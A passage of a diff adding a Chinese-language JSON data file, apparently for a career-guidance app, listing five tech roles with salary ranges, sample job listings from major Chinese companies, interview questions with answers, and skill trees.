@@ -1,0 +1,6602 @@
+[
+  {
+    "id": "frontend",
+    "icon": "🎨",
+    "title": "前端工程师",
+    "desc": "构建用户界面，负责网站/App的交互体验",
+    "salary": "15k-35k",
+    "demand": "高",
+    "learningPath": [
+      "HTML5 / CSS3 基础",
+      "JavaScript 深入",
+      "React / Vue 框架",
+      "数据结构与算法",
+      "计算机网络与性能优化",
+      "工程化与部署"
+    ],
+    "requirements": [
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "字节跳动",
+        "position": "前端开发工程师",
+        "salary": "25k-50k·15薪",
+        "tags": [
+          "React/Vue",
+          "TypeScript",
+          "工程化经验",
+          "3年以上"
+        ],
+        "desc": "负责抖音/TikTok等核心产品前端架构设计与性能优化"
+      },
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "腾讯",
+        "position": "前端开发(微信事业群)",
+        "salary": "20k-45k·16薪",
+        "tags": [
+          "React",
+          "Node.js",
+          "跨平台开发",
+          "开源项目加分"
+        ],
+        "desc": "参与微信小程序和公众号H5页面开发"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "阿里巴巴",
+        "position": "高级前端工程师",
+        "salary": "25k-55k·16薪",
+        "tags": [
+          "框架源码",
+          "性能优化",
+          "Node.js全栈",
+          "团队管理"
+        ],
+        "desc": "负责电商平台前端工程化体系建设"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "美团",
+        "position": "前端开发专家",
+        "salary": "30k-60k·15薪",
+        "tags": [
+          "React Native/Flutter",
+          "微前端",
+          "监控体系",
+          "5年以上"
+        ],
+        "desc": "前端性能监控和用户体验度量平台搭建"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "小红书",
+        "position": "资深前端工程师",
+        "salary": "20k-35k·14薪",
+        "tags": [
+          "Vue/React",
+          "移动端适配",
+          "性能优化",
+          "Node.js"
+        ],
+        "desc": "负责社区内容展示和交互体验优化"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "拼多多",
+        "position": "前端开发工程师",
+        "salary": "22k-45k·16薪",
+        "tags": [
+          "React",
+          "Webpack",
+          "性能优化",
+          "小程序"
+        ],
+        "desc": "负责拼多多H5页面和微信小程序开发"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "网易",
+        "position": "高级前端开发",
+        "salary": "20k-40k·16薪",
+        "tags": [
+          "React/Vue",
+          "Node.js",
+          "WebGL",
+          "可视化"
+        ],
+        "desc": "负责网易云音乐Web端和可视化数据平台"
+      },
+      {
+        "category": "soft",
+        "highlight": false,
+        "company": "字节跳动",
+        "position": "前端团队Leader",
+        "salary": "40k-70k·15薪",
+        "tags": [
+          "5年以上",
+          "带团队经验",
+          "技术规划",
+          "跨部门协作"
+        ],
+        "desc": "负责前端团队管理与技术方向规划"
+      },
+      {
+        "category": "soft",
+        "highlight": false,
+        "company": "腾讯",
+        "position": "前端技术专家(T10+)",
+        "salary": "45k-80k·16薪",
+        "tags": [
+          "架构设计",
+          "技术影响力",
+          "开源贡献",
+          "行业影响力"
+        ],
+        "desc": "负责部门级别前端技术架构与人才培养"
+      },
+      {
+        "category": "bonus",
+        "highlight": false,
+        "company": "蚂蚁集团",
+        "position": "前端开发P7/P8",
+        "salary": "30k-60k·16薪",
+        "tags": [
+          "全栈能力",
+          "Serverless",
+          "移动端跨平台",
+          "技术博客"
+        ],
+        "desc": "加分项：有技术博客或开源项目维护经验"
+      },
+      {
+        "category": "bonus",
+        "highlight": false,
+        "company": "B站",
+        "position": "前端开发(直播)",
+        "salary": "25k-50k·15薪",
+        "tags": [
+          "WebRTC",
+          "Canvas/WebGL",
+          "音视频处理",
+          "SSR"
+        ],
+        "desc": "加分项：有直播/音视频相关前端开发经验"
+      },
+      {
+        "category": "bonus",
+        "highlight": false,
+        "company": "Shopee",
+        "position": "Senior Frontend",
+        "salary": "30k-55k·14薪",
+        "tags": [
+          "React生态",
+          "国际化方案",
+          "性能监控",
+          "英语流利"
+        ],
+        "desc": "加分项：有国际化产品开发经验，英语可作为工作语言"
+      }
+    ],
+    "interviewQuestions": [
+      {
+        "category": "JavaScript",
+        "difficulty": "medium",
+        "q": "解释Event Loop机制，宏任务与微任务的区别？",
+        "a": "Event Loop是JS处理异步的核心机制。每次事件循环执行一个宏任务(setTimeout/setInterval/I/O)，然后清空所有微任务(Promise.then/MutationObserver)。理解这个顺序对编写异步代码至关重要。面试常见追问：async/await与Promise.then的执行顺序差异。",
+        "link": "https://developer.mozilla.org/zh-CN/docs/Web/JavaScript/EventLoop"
+      },
+      {
+        "category": "CSS",
+        "difficulty": "medium",
+        "q": "BFC是什么？如何创建？有什么应用场景？",
+        "a": "BFC(块级格式化上下文)是独立的渲染区域，内部元素的布局不受外部影响。创建方式：overflow不为visible、display:flex/grid、position:absolute/fixed、float等。常用于清除浮动、防止margin重叠、自适应两栏布局。",
+        "link": "https://developer.mozilla.org/zh-CN/docs/Web/CSS/CSS_display/Block_formatting_context"
+      },
+      {
+        "category": "React",
+        "difficulty": "hard",
+        "q": "React Fiber架构解决了什么问题？它的调度优先级机制是怎样的？",
+        "a": "Fiber将渲染工作拆分为可中断的小任务，支持优先级调度，使得浏览器有时间处理用户交互和动画，避免长任务阻塞主线程。调度优先级：Immediate > UserBlocking > Normal > Low > Idle。关键API：requestIdleCallback、Scheduler包。",
+        "link": "https://react.dev/learn"
+      },
+      {
+        "category": "HTTP",
+        "difficulty": "medium",
+        "q": "HTTP/2相比HTTP/1.1做了哪些优化？HTTP/3又带来了什么？",
+        "a": "HTTP/2：二进制分帧层、多路复用(单连接多请求并行)、头部压缩(HPACK)、服务器推送。HTTP/3：基于QUIC(UDP)，0-RTT握手、无队头阻塞、连接迁移。核心解决了TCP层的队头阻塞问题。",
+        "link": "https://developer.mozilla.org/zh-CN/docs/Web/HTTP/Basics_of_HTTP/Evolution_of_HTTP"
+      },
+      {
+        "category": "JavaScript",
+        "difficulty": "hard",
+        "q": "V8引擎的垃圾回收机制是怎样的？新生代和老生代分别使用什么算法？",
+        "a": "V8采用分代回收：新生代(1-8MB)使用Scavenge算法(Cheney复制)，存活对象晋升老生代；老生代使用Mark-Sweep(标记清除)和Mark-Compact(标记整理)结合。增量标记和惰性清除减少GC停顿。新V8还加入了Concurrent Marking并发标记。",
+        "link": "https://v8.dev/blog/trash-talk"
+      },
+      {
+        "category": "Webpack",
+        "difficulty": "easy",
+        "q": "Webpack的Loader和Plugin有什么区别？",
+        "a": "Loader是文件转换器，在模块加载时对文件内容进行转换(如babel-loader转译JS、css-loader处理CSS)；Plugin是功能扩展器，在Webpack构建生命周期中通过钩子扩展功能(如打包优化、资源管理、环境变量注入等)。",
+        "link": "https://webpack.js.org/concepts/"
+      },
+      {
+        "category": "CSS",
+        "difficulty": "easy",
+        "q": "CSS伪类和伪元素的区别？各举3个常用例子。",
+        "a": "伪类用单冒号(:)，表示元素的特定状态，如:hover、:nth-child(n)、:focus。伪元素用双冒号(::)，创建文档树之外的抽象元素，如::before、::after、::placeholder。注意：CSS2中用单冒号也兼容伪元素。",
+        "link": "https://developer.mozilla.org/zh-CN/docs/Learn/CSS/Building_blocks/Selectors/Pseudo-classes_and_pseudo-elements"
+      }
+    ],
+    "skillTree": [
+      {
+        "name": "前端基础",
+        "type": "core",
+        "children": [
+          {
+            "name": "HTML5 / CSS3",
+            "type": "core",
+            "children": [
+              {
+                "name": "Flexbox / Grid 布局",
+                "type": "core",
+                "proficiency": "精通"
+              },
+              {
+                "name": "CSS 动画与过渡",
+                "type": "recommended",
+                "proficiency": "熟练"
+              },
+              {
+                "name": "响应式设计",
+                "type": "core",
+                "proficiency": "精通"
+              },
+              {
+                "name": "BEM / CSS Modules",
+                "type": "recommended",
+                "proficiency": "入门"
+              }
+            ]
+          },
+          {
+            "name": "JavaScript",
+            "type": "core",
+            "courseId": "clang",
+            "children": [
+              {
+                "name": "ES6+ 核心语法",
+                "type": "core",
+                "proficiency": "精通"
+              },
+              {
+                "name": "异步编程(Promise/async)",
+                "type": "core",
+                "proficiency": "精通"
+              },
+              {
+                "name": "DOM / BOM API",
+                "type": "core",
+                "proficiency": "熟练"
+              },
+              {
+                "name": "Event Loop 机制",
+                "type": "core",
+                "proficiency": "熟练"
+              }
+            ]
+          },
+          {
+            "name": "TypeScript",
+            "type": "recommended",
+            "children": [
+              {
+                "name": "类型系统与泛型",
+                "type": "recommended",
+                "proficiency": "熟练"
+              },
+              {
+                "name": "工具类型",
+                "type": "optional",
+                "proficiency": "入门"
+              }
+            ]
+          }
+        ]
+      },
+      {
+        "name": "框架与生态",
+        "type": "core",
+        "children": [
+          {
+            "name": "React",
+            "type": "recommended",
+            "children": [
+              {
+                "name": "Hooks 与状态管理",
+                "type": "core",
+                "proficiency": "精通"
+              },
+              {
+                "name": "React Router",
+                "type": "core",
+                "proficiency": "熟练"
+              },
+              {
+                "name": "Next.js / SSR",
+                "type": "recommended",
+                "proficiency": "入门"
+              }
+            ]
+          },
+          {
+            "name": "Vue",
+            "type": "recommended",
+            "children": [
+              {
+                "name": "Composition API",
+                "type": "core",
+                "proficiency": "熟练"
+              },
+              {
+                "name": "Pinia / Router",
+                "type": "recommended",
+                "proficiency": "入门"
+              }
+            ]
+          }
+        ]
+      },
+      {
+        "name": "工程化",
+        "type": "core",
+        "children": [
+          {
+            "name": "Webpack / Vite",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "ESLint / Prettier",
+            "type": "recommended",
+            "proficiency": "精通"
+          },
+          {
+            "name": "Git 工作流",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "CI/CD",
+            "type": "recommended",
+            "proficiency": "入门"
+          }
+        ]
+      },
+      {
+        "name": "性能优化",
+        "type": "core",
+        "children": [
+          {
+            "name": "懒加载与代码分割",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "缓存策略",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "图片与字体优化",
+            "type": "recommended",
+            "proficiency": "熟练"
+          }
+        ]
+      }
+    ],
+    "skills": [
+      {
+        "name": "HTML/CSS",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "JavaScript/TypeScript",
+        "importance": 5,
+        "courseId": "clang"
+      },
+      {
+        "name": "React/Vue框架",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "Webpack/Vite工程化",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "Node.js",
+        "importance": 3,
+        "courseId": null
+      }
+    ]
+  },
+  {
+    "id": "backend",
+    "icon": "⚙️",
+    "title": "后端工程师",
+    "desc": "处理服务器逻辑、数据库与API设计",
+    "salary": "18k-40k",
+    "demand": "高",
+    "learningPath": [
+      "编程语言基础",
+      "数据结构与算法",
+      "计算机网络",
+      "操作系统",
+      "数据库",
+      "分布式系统"
+    ],
+    "requirements": [
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "字节跳动",
+        "position": "后端开发工程师",
+        "salary": "30k-60k·15薪",
+        "tags": [
+          "Go/Java",
+          "微服务",
+          "高并发",
+          "分布式系统"
+        ],
+        "desc": "负责抖音/TikTok后端核心服务架构设计与性能优化"
+      },
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "阿里巴巴",
+        "position": "Java后端工程师",
+        "salary": "25k-55k·16薪",
+        "tags": [
+          "Java精通",
+          "Spring全家桶",
+          "MySQL调优",
+          "中间件"
+        ],
+        "desc": "参与双11等大规模电商系统后端开发"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "腾讯",
+        "position": "后台开发工程师",
+        "salary": "25k-50k·16薪",
+        "tags": [
+          "C++/Go",
+          "Linux编程",
+          "网络协议",
+          "性能调优"
+        ],
+        "desc": "负责微信/QQ等社交产品后台服务"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "美团",
+        "position": "后端开发专家",
+        "salary": "30k-60k·15薪",
+        "tags": [
+          "高并发架构",
+          "服务治理",
+          "消息队列",
+          "5年以上"
+        ],
+        "desc": "负责外卖/打车等高并发场景后端架构"
+      }
+    ],
+    "interviewQuestions": [
+      {
+        "category": "数据库",
+        "difficulty": "medium",
+        "q": "MySQL索引底层为什么选择B+Tree？",
+        "a": "B+Tree非叶子节点只存索引不存数据，单次IO可加载更多索引项；叶子节点形成有序链表，便于范围查询。",
+        "link": "https://dev.mysql.com/doc/refman/8.0/en/optimization-indexes.html"
+      },
+      {
+        "category": "Redis",
+        "difficulty": "medium",
+        "q": "Redis持久化RDB与AOF的区别？缓存穿透/击穿/雪崩？",
+        "a": "RDB是快照备份，AOF是追加日志。穿透用布隆过滤器+缓存空值；击穿为热点数据不过期+互斥锁；雪崩设置随机过期时间+多级缓存架构+限流降级。",
+        "link": "https://redis.io/docs/latest/operate/oss_and_stack/management/persistence/"
+      },
+      {
+        "category": "网络",
+        "difficulty": "hard",
+        "q": "TCP三次握手与四次挥手，TIME_WAIT的意义？",
+        "a": "握手(SYN→SYN-ACK→ACK)建立连接；挥手(FIN→ACK+FIN→ACK)断开。TIME_WAIT(2MSL)确保最后的ACK能重传、让旧报文在网络中消失。",
+        "link": "https://datatracker.ietf.org/doc/html/rfc793"
+      },
+      {
+        "category": "并发",
+        "difficulty": "hard",
+        "q": "synchronized和ReentrantLock的区别？",
+        "a": "synchronized是JVM内置，自动释放锁；ReentrantLock支持公平锁、可中断、tryLock超时、多条件变量，更灵活但需手动释放。",
+        "link": "https://docs.oracle.com/javase/8/docs/api/java/util/concurrent/locks/ReentrantLock.html"
+      }
+    ],
+    "skillTree": [
+      {
+        "name": "编程语言",
+        "type": "core",
+        "children": [
+          {
+            "name": "Java",
+            "type": "core",
+            "courseId": "clang",
+            "children": [
+              {
+                "name": "JVM内存模型与GC",
+                "type": "core",
+                "importance": 5
+              },
+              {
+                "name": "集合框架与并发编程",
+                "type": "core",
+                "importance": 5
+              },
+              {
+                "name": "Spring / Spring Boot",
+                "type": "core",
+                "importance": 5
+              }
+            ]
+          },
+          {
+            "name": "Go",
+            "type": "recommended",
+            "children": [
+              {
+                "name": "Goroutine与Channel",
+                "type": "recommended",
+                "importance": 4
+              },
+              {
+                "name": "GC机制",
+                "type": "recommended",
+                "importance": 3
+              }
+            ]
+          }
+        ]
+      },
+      {
+        "name": "数据库",
+        "type": "core",
+        "children": [
+          {
+            "name": "MySQL",
+            "type": "core",
+            "children": [
+              {
+                "name": "索引优化与SQL调优",
+                "type": "core",
+                "importance": 5
+              },
+              {
+                "name": "事务与MVCC",
+                "type": "core",
+                "importance": 4
+              },
+              {
+                "name": "分库分表策略",
+                "type": "recommended",
+                "importance": 3
+              }
+            ]
+          },
+          {
+            "name": "Redis",
+            "type": "core",
+            "children": [
+              {
+                "name": "数据结构与使用场景",
+                "type": "core",
+                "importance": 5
+              },
+              {
+                "name": "持久化与集群方案",
+                "type": "core",
+                "importance": 4
+              }
+            ]
+          }
+        ]
+      },
+      {
+        "name": "分布式",
+        "type": "core",
+        "children": [
+          {
+            "name": "消息队列(Kafka/RabbitMQ)",
+            "type": "core",
+            "importance": 4
+          },
+          {
+            "name": "RPC与微服务治理",
+            "type": "recommended",
+            "importance": 3
+          },
+          {
+            "name": "分布式事务与锁",
+            "type": "recommended",
+            "importance": 3
+          }
+        ]
+      }
+    ],
+    "skills": [
+      {
+        "name": "Java/Go/Python",
+        "importance": 5,
+        "courseId": "clang"
+      },
+      {
+        "name": "MySQL/Redis",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "Spring/微服务",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "Linux系统",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "分布式系统",
+        "importance": 4,
+        "courseId": null
+      }
+    ]
+  },
+  {
+    "id": "algorithm",
+    "icon": "🧠",
+    "title": "算法工程师",
+    "desc": "研究机器学习/深度学习算法，解决复杂建模问题",
+    "salary": "25k-60k",
+    "demand": "高",
+    "learningPath": [
+      "数学基础",
+      "编程与数据结构",
+      "机器学习理论",
+      "深度学习",
+      "NLP/CV方向深耕",
+      "工程化部署"
+    ],
+    "requirements": [
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "字节跳动",
+        "position": "算法工程师(推荐)",
+        "salary": "35k-70k·15薪",
+        "tags": [
+          "推荐系统",
+          "深度学习",
+          "大规模数据处理",
+          "顶会论文优先"
+        ],
+        "desc": "负责抖音/头条推荐算法模型的研发与迭代"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "百度",
+        "position": "NLP算法工程师",
+        "salary": "30k-65k·16薪",
+        "tags": [
+          "NLP/CV",
+          "PyTorch",
+          "大模型经验",
+          "学术背景"
+        ],
+        "desc": "参与文心一言等大模型训练与微调"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "商汤科技",
+        "position": "计算机视觉研究员",
+        "salary": "30k-60k·14薪",
+        "tags": [
+          "CV顶会",
+          "模型架构设计",
+          "C++/CUDA",
+          "博士优先"
+        ],
+        "desc": "负责计算机视觉前沿算法的研发与落地"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "快手",
+        "position": "推荐算法工程师",
+        "salary": "30k-60k·16薪",
+        "tags": [
+          "推荐/广告",
+          "特征工程",
+          "AB实验",
+          "Spark/Flink"
+        ],
+        "desc": "负责短视频推荐系统和广告投放算法优化"
+      }
+    ],
+    "interviewQuestions": [
+      {
+        "category": "ML基础",
+        "difficulty": "easy",
+        "q": "L1正则化和L2正则化的区别？",
+        "a": "L1(Lasso)产生稀疏解，可做特征选择；L2(Ridge)使权重均匀收缩，防止过拟合。",
+        "link": "https://scikit-learn.org/stable/modules/linear_model.html"
+      },
+      {
+        "category": "深度学习",
+        "difficulty": "hard",
+        "q": "Transformer中的Self-Attention计算复杂度是多少？",
+        "a": "标准Self-Attention的复杂度为O(n²·d)，催生了Sparse Attention、FlashAttention等优化方案。",
+        "link": "https://arxiv.org/abs/1706.03762"
+      },
+      {
+        "category": "工程",
+        "difficulty": "medium",
+        "q": "过拟合的常见表现？如何诊断和缓解？",
+        "a": "训练loss持续下降但验证loss上升。缓解：正则化、Dropout、Early Stopping、交叉验证。",
+        "link": "https://www.deeplearningbook.org/"
+      },
+      {
+        "category": "推荐系统",
+        "difficulty": "medium",
+        "q": "推荐系统的冷启动问题如何解决？",
+        "a": "用户冷启动：利用人口统计信息、热门推荐、引导标注偏好。物品冷启动：利用内容特征、知识图谱、EE策略。",
+        "link": "https://developers.google.com/machine-learning/recommendation"
+      }
+    ],
+    "skillTree": [
+      {
+        "name": "数学基础",
+        "type": "core",
+        "children": [
+          {
+            "name": "线性代数",
+            "type": "core",
+            "importance": 5
+          },
+          {
+            "name": "概率论与数理统计",
+            "type": "core",
+            "importance": 5
+          },
+          {
+            "name": "最优化方法",
+            "type": "core",
+            "importance": 4
+          }
+        ]
+      },
+      {
+        "name": "编程能力",
+        "type": "core",
+        "children": [
+          {
+            "name": "Python",
+            "type": "core",
+            "importance": 5
+          },
+          {
+            "name": "SQL与数据处理",
+            "type": "core",
+            "importance": 4
+          }
+        ]
+      },
+      {
+        "name": "机器学习",
+        "type": "core",
+        "children": [
+          {
+            "name": "经典算法(LR/SVM/GBDT)",
+            "type": "core",
+            "importance": 5
+          },
+          {
+            "name": "特征工程",
+            "type": "core",
+            "importance": 4
+          },
+          {
+            "name": "模型评估与AB测试",
+            "type": "core",
+            "importance": 4
+          }
+        ]
+      },
+      {
+        "name": "深度学习",
+        "type": "core",
+        "children": [
+          {
+            "name": "CNN / RNN / Transformer",
+            "type": "core",
+            "importance": 5
+          },
+          {
+            "name": "PyTorch / TensorFlow",
+            "type": "core",
+            "importance": 5
+          },
+          {
+            "name": "模型压缩与部署",
+            "type": "recommended",
+            "importance": 3
+          }
+        ]
+      }
+    ],
+    "skills": [
+      {
+        "name": "Python",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "机器学习/深度学习",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "PyTorch/TensorFlow",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "数学(线代/概率/统计)",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "NLP/CV",
+        "importance": 4,
+        "courseId": null
+      }
+    ]
+  },
+  {
+    "id": "mobile",
+    "icon": "📱",
+    "title": "移动端开发工程师",
+    "desc": "开发iOS/Android原生应用或跨平台应用",
+    "salary": "18k-40k",
+    "demand": "高",
+    "learningPath": [
+      "编程语言基础",
+      "原生UI框架",
+      "网络与数据存储",
+      "跨平台框架",
+      "性能优化与发布",
+      "架构与设计模式"
+    ],
+    "requirements": [
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "字节跳动",
+        "position": "iOS/Android开发工程师",
+        "salary": "25k-55k·15薪",
+        "tags": [
+          "Swift/Kotlin",
+          "性能优化",
+          "组件化架构",
+          "3年以上"
+        ],
+        "desc": "负责抖音/TikTok移动端核心功能开发与架构设计"
+      },
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "腾讯",
+        "position": "移动端开发工程师",
+        "salary": "20k-45k·16薪",
+        "tags": [
+          "Flutter/RN",
+          "原生开发",
+          "跨平台经验",
+          "开源项目"
+        ],
+        "desc": "参与微信/QQ移动端功能迭代和性能优化"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "阿里巴巴",
+        "position": "高级移动开发工程师",
+        "salary": "25k-55k·16薪",
+        "tags": [
+          "iOS/Android",
+          "模块化",
+          "性能调优",
+          "团队管理"
+        ],
+        "desc": "负责电商APP移动端架构设计与技术规划"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "美团",
+        "position": "移动端开发专家",
+        "salary": "30k-60k·15薪",
+        "tags": [
+          "性能优化",
+          "动态化框架",
+          "跨平台",
+          "5年以上"
+        ],
+        "desc": "负责美团APP移动端基础架构与性能体系建设"
+      }
+    ],
+    "interviewQuestions": [
+      {
+        "category": "iOS",
+        "difficulty": "medium",
+        "q": "Swift中struct和class的区别？什么时候用哪个？",
+        "a": "struct是值类型(栈分配)，class是引用类型(堆分配)；struct自动线程安全、无继承；class支持继承、类型转换、析构器。首选struct，需要共享状态/继承时用class。",
+        "link": "https://docs.swift.org/swift-book/LanguageGuide/ClassesAndStructures.html"
+      },
+      {
+        "category": "Android",
+        "difficulty": "hard",
+        "q": "Android的Handler消息机制原理？",
+        "a": "Handler关联Looper(MessageQueue)，通过sendMessage将Message入队，Looper循环取消息交给Handler.handleMessage处理。核心解决子线程更新UI的问题，涉及ThreadLocal实现线程隔离。",
+        "link": "https://developer.android.com/reference/android/os/Handler"
+      },
+      {
+        "category": "Flutter",
+        "difficulty": "medium",
+        "q": "Flutter的三棵树是什么？",
+        "a": "Widget树(配置描述)、Element树(实例化Widget)、RenderObject树(实际渲染布局)。Widget是不可变的配置，Element是可变的实例，RenderObject负责布局和绘制。",
+        "link": "https://docs.flutter.dev/resources/architectural-overview"
+      },
+      {
+        "category": "通用",
+        "difficulty": "medium",
+        "q": "App启动优化有哪些策略？",
+        "a": "冷启动优化：闪屏页简化、延迟初始化三方SDK、懒加载、启动任务调度器；热启动优化：减少Application onCreate耗时、控制后台Service。",
+        "link": "https://developer.android.com/topic/performance/vitals/launch-time"
+      }
+    ],
+    "skillTree": [
+      {
+        "name": "原生开发",
+        "type": "core",
+        "children": [
+          {
+            "name": "iOS(Swift/SwiftUI)",
+            "type": "recommended",
+            "children": [
+              {
+                "name": "Swift语言基础",
+                "type": "core",
+                "proficiency": "精通"
+              },
+              {
+                "name": "SwiftUI/UIKit",
+                "type": "core",
+                "proficiency": "熟练"
+              },
+              {
+                "name": "CoreData/SQLite",
+                "type": "recommended",
+                "proficiency": "熟练"
+              }
+            ]
+          },
+          {
+            "name": "Android(Kotlin/Java)",
+            "type": "recommended",
+            "children": [
+              {
+                "name": "Kotlin语言",
+                "type": "core",
+                "proficiency": "精通"
+              },
+              {
+                "name": "Jetpack Compose",
+                "type": "core",
+                "proficiency": "熟练"
+              },
+              {
+                "name": "Room数据库",
+                "type": "recommended",
+                "proficiency": "熟练"
+              }
+            ]
+          }
+        ]
+      },
+      {
+        "name": "跨平台框架",
+        "type": "core",
+        "children": [
+          {
+            "name": "Flutter(Dart)",
+            "type": "recommended",
+            "children": [
+              {
+                "name": "Widget与状态管理",
+                "type": "core",
+                "proficiency": "熟练"
+              },
+              {
+                "name": "原生插件开发",
+                "type": "recommended",
+                "proficiency": "入门"
+              }
+            ]
+          },
+          {
+            "name": "React Native",
+            "type": "optional",
+            "children": [
+              {
+                "name": "组件与导航",
+                "type": "optional",
+                "proficiency": "入门"
+              },
+              {
+                "name": "原生模块桥接",
+                "type": "optional",
+                "proficiency": "入门"
+              }
+            ]
+          }
+        ]
+      },
+      {
+        "name": "性能与发布",
+        "type": "core",
+        "children": [
+          {
+            "name": "内存分析与泄漏排查",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "启动与渲染优化",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "应用商店上架流程",
+            "type": "core",
+            "proficiency": "精通"
+          }
+        ]
+      }
+    ],
+    "skills": [
+      {
+        "name": "Swift/Kotlin",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "Flutter/React Native",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "iOS/Android SDK",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "性能优化",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "App发布流程",
+        "importance": 3,
+        "courseId": null
+      }
+    ]
+  },
+  {
+    "id": "dataeng",
+    "icon": "🗄️",
+    "title": "数据分析师",
+    "desc": "用SQL/Python分析业务数据，驱动数据决策",
+    "salary": "12k-30k",
+    "demand": "高",
+    "learningPath": [
+      "SQL基础与进阶",
+      "Python数据分析",
+      "统计学基础",
+      "数据可视化与BI工具",
+      "业务分析方法论",
+      "机器学习基础"
+    ],
+    "requirements": [
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "字节跳动",
+        "position": "数据分析师",
+        "salary": "18k-35k·15薪",
+        "tags": [
+          "SQL精通",
+          "Python",
+          "AB测试",
+          "数据看板"
+        ],
+        "desc": "负责抖音/TikTok用户行为数据分析与增长策略"
+      },
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "腾讯",
+        "position": "数据分析师",
+        "salary": "15k-30k·16薪",
+        "tags": [
+          "SQL/Hive",
+          "Python/R",
+          "统计建模",
+          "业务理解"
+        ],
+        "desc": "负责微信/QQ产品数据分析和用户画像建设"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "美团",
+        "position": "高级数据分析师",
+        "salary": "20k-40k·15薪",
+        "tags": [
+          "数据挖掘",
+          "机器学习",
+          "指标体系",
+          "3年以上"
+        ],
+        "desc": "负责外卖/打车业务数据驱动决策与模型搭建"
+      },
+      {
+        "category": "soft",
+        "highlight": false,
+        "company": "阿里巴巴",
+        "position": "数据产品经理(分析方向)",
+        "salary": "20k-45k·16薪",
+        "tags": [
+          "数据产品",
+          "用户增长",
+          "策略分析",
+          "跨部门协作"
+        ],
+        "desc": "负责数据产品规划与业务增长策略分析"
+      }
+    ],
+    "interviewQuestions": [
+      {
+        "category": "SQL",
+        "difficulty": "medium",
+        "q": "SQL窗口函数ROW_NUMBER、RANK、DENSE_RANK的区别？",
+        "a": "ROW_NUMBER顺序编号不重复；RANK相同值相同排名但跳号(1,2,2,4)；DENSE_RANK相同值相同排名不跳号(1,2,2,3)。适合做分组TopN和排名分析。",
+        "link": "https://dev.mysql.com/doc/refman/8.0/en/window-function-descriptions.html"
+      },
+      {
+        "category": "统计",
+        "difficulty": "medium",
+        "q": "AB测试的统计原理和样本量计算？",
+        "a": "基于假设检验(H0无差异、H1有差异)，用t检验或z检验比较实验组和对照组。样本量取决于效应量、显著性水平(α=0.05)和统计功效(1-β=0.8)。MDE越小需要样本越大。",
+        "link": "https://www.evanmiller.org/ab-testing/sample-size.html"
+      },
+      {
+        "category": "业务",
+        "difficulty": "easy",
+        "q": "如何分析日活DAU下降的原因？",
+        "a": "用拆解分析：DAU=新增+留存+回流。检查各渠道新增变化、版本更新留存率、竞品活动影响、节假日效应。通过细分维度(地区/版本/用户群)定位问题来源。",
+        "link": ""
+      },
+      {
+        "category": "Python",
+        "difficulty": "easy",
+        "q": "Pandas中merge和join的区别？",
+        "a": "merge基于列值合并两张表(类似SQL JOIN)，支持inner/left/right/outer；join基于索引合并，是merge的简化版。merge更灵活，常用于数据关联分析。",
+        "link": "https://pandas.pydata.org/docs/reference/api/pandas.DataFrame.merge.html"
+      }
+    ],
+    "skillTree": [
+      {
+        "name": "数据处理",
+        "type": "core",
+        "children": [
+          {
+            "name": "SQL",
+            "type": "core",
+            "children": [
+              {
+                "name": "多表关联查询",
+                "type": "core",
+                "proficiency": "精通"
+              },
+              {
+                "name": "窗口函数与分析",
+                "type": "core",
+                "proficiency": "熟练"
+              },
+              {
+                "name": "Hive/Spark SQL",
+                "type": "recommended",
+                "proficiency": "入门"
+              }
+            ]
+          },
+          {
+            "name": "Python",
+            "type": "core",
+            "children": [
+              {
+                "name": "Pandas/NumPy",
+                "type": "core",
+                "proficiency": "精通"
+              },
+              {
+                "name": "Matplotlib/Seaborn",
+                "type": "core",
+                "proficiency": "熟练"
+              }
+            ]
+          }
+        ]
+      },
+      {
+        "name": "分析能力",
+        "type": "core",
+        "children": [
+          {
+            "name": "统计学基础",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "AB测试与实验设计",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "指标体系搭建",
+            "type": "recommended",
+            "proficiency": "熟练"
+          }
+        ]
+      },
+      {
